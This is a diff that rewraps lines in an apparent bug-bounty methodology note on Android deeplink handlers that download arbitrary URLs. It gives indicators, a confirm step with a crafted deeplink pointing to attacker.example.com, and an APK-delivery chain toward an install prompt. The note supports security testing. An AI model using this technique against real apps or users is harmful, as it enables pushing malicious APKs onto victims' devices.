@@ -2,14 +2,21 @@
 
 ## Overview
 
-Android apps exposing custom URI scheme deeplink handlers (e.g., `targetapp://video/`) sometimes accept arbitrary URLs via query parameters without validating file type or source domain. Victim opening crafted deeplink → target app fetches and downloads attacker-controlled file. If file manager installed, downloaded APKs may be launched with minimal additional user interaction.
+Android apps exposing custom URI scheme deeplink handlers (e.g.,
+`targetapp://video/`) sometimes accept arbitrary URLs via query parameters
+without validating file type or source domain. Victim opening crafted deeplink →
+target app fetches and downloads attacker-controlled file. If file manager
+installed, downloaded APKs may be launched with minimal additional user
+interaction.
 
 ## Indicators
 
 - App registers custom URI scheme with deeplink intent filters
-- Deeplink handler accepts URL-bearing query parameter (`href`, `url`, `link`, `redirect`) and fetches remote resource
+- Deeplink handler accepts URL-bearing query parameter (`href`, `url`, `link`,
+  `redirect`) and fetches remote resource
 - No domain allowlist or file-extension validation
-- Downloaded content written to external/shared storage accessible to file manager
+- Downloaded content written to external/shared storage accessible to file
+  manager
 - No MIME type checking
 
 ## Exploitation
@@ -77,7 +84,8 @@ User-Agent: Dalvik/2.1.0 (Linux; U; Android 10; <device model>)
 ### CONFIRM
 
 1. Host benign text file at `https://attacker.example.com/test.txt`
-2. Craft deeplink: `targetapp://video/?href=https://attacker.example.com/test.txt`
+2. Craft deeplink:
+   `targetapp://video/?href=https://attacker.example.com/test.txt`
 3. Open on test device
 4. Observe HTTP request in server logs — confirms arbitrary URL fetch
 
@@ -91,11 +99,16 @@ User-Agent: Dalvik/2.1.0 (Linux; U; Android 10; <device model>)
 1. Ensure test device has file manager
 2. Deliver APK deeplink
 3. Observe whether file manager surfaces "Install" prompt
-4. Document chain: deeplink → app download → file manager prompt → install dialog
+4. Document chain: deeplink → app download → file manager prompt → install
+   dialog
 
 ## Key Takeaways
 
-- Deeplink handlers built for in-app navigation then extended to accept external URLs without web-convention sanitization.
-- Where to look: `AndroidManifest.xml` intent filters for custom schemes; smali/Java for `getQueryParameter("href")`, `getQueryParameter("url")`; handlers labelled `video`, `media`, `open`, `redirect` are high-value.
+- Deeplink handlers built for in-app navigation then extended to accept external
+  URLs without web-convention sanitization.
+- Where to look: `AndroidManifest.xml` intent filters for custom schemes;
+  smali/Java for `getQueryParameter("href")`, `getQueryParameter("url")`;
+  handlers labelled `video`, `media`, `open`, `redirect` are high-value.
 - Severity: P3 arbitrary file download → P2 near-RCE when file manager present.
-- Variations: same pattern with `url`, `link`, `redirect`, `source`, `path` parameter names.
+- Variations: same pattern with `url`, `link`, `redirect`, `source`, `path`
+  parameter names.
